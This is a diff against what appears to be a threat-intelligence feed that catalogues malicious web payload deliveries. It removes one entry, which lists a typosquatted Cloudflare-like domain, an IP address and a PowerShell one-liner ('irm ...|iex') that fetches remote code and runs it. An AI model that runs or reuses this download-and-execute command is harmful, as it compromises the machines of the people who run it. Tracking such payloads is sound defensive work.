@@ -8004,24 +8004,5 @@
     ],
     "ReportId": "cmxfkd33j01bn0omlqyiauz29",
     "ScannedAt": "2026-12-09T03:23:42.489000+00:00"
-  },
-  {
-    "UrlDomain": "designsister.com.au",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/3391307b41b6502c"
-    ],
-    "IP": [
-      "27.50.67.245"
-    ],
-    "Related": [],
-    "Payload": "irm 'cloflare-codes.beer/3391307b41b6502c'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/3391307b41b6502c"
-    ],
-    "ReportId": "cmxfi7x3801a20omlob76oifw",
-    "ScannedAt": "2026-12-09T02:23:42.197000+00:00"
   }
 ]
